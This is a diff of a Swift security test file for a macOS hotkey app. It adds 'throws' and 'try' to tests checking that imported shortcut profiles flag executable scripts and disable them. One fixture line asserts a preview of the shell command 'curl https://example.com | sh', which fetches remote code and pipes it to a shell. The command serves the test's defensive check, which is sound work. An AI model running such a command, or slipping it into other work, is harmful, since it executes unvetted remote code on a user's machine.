@@ -125,7 +125,7 @@ final class SecurityTests: XCTestCase {
     }
 
     @MainActor
-    func testProfileImportDetectsScriptsAndCanImportDisabled() async {
+    func testProfileImportDetectsScriptsAndCanImportDisabled() async throws {
         let backend = InMemoryPreferencesBackend()
         let storage = CustomHotkeyStorage(fileURL: tempDir.appendingPathComponent("hotkeys.json"))
         let store = ShortcutStore(
@@ -159,7 +159,7 @@ final class SecurityTests: XCTestCase {
         XCTAssertEqual(shellPreview?.details, "Shell: curl https://example.com | sh")
 
         // Importing with disableExecutableScripts = true disables the shell hotkey while keeping Launch App enabled
-        await store.applyImport(profile, disableExecutableScripts: true)
+        try await store.applyImport(profile, disableExecutableScripts: true)
         XCTAssertEqual(store.customHotkey(id: shellHotkey.id)?.isEnabled, false)
         XCTAssertEqual(store.customHotkey(id: appHotkey.id)?.isEnabled, true)
     }
@@ -253,7 +253,7 @@ final class SecurityTests: XCTestCase {
     }
 
     @MainActor
-    func testNonWebOpenURLIsClassifiedAsExecutableAndDisabledOnImport() async {
+    func testNonWebOpenURLIsClassifiedAsExecutableAndDisabledOnImport() async throws {
         let backend = InMemoryPreferencesBackend()
         let storage = CustomHotkeyStorage(fileURL: tempDir.appendingPathComponent("hotkeys.json"))
         let store = ShortcutStore(
@@ -290,7 +290,7 @@ final class SecurityTests: XCTestCase {
 
         let profile = ShortcutProfile(custom: [localOpen, customSchemeOpen, webOpen])
         XCTAssertTrue(profile.containsExecutableScripts)
-        await store.applyImport(profile, disableExecutableScripts: true)
+        try await store.applyImport(profile, disableExecutableScripts: true)
 
         XCTAssertEqual(store.customHotkey(id: localOpen.id)?.isEnabled, false)
         XCTAssertEqual(store.customHotkey(id: customSchemeOpen.id)?.isEnabled, false)
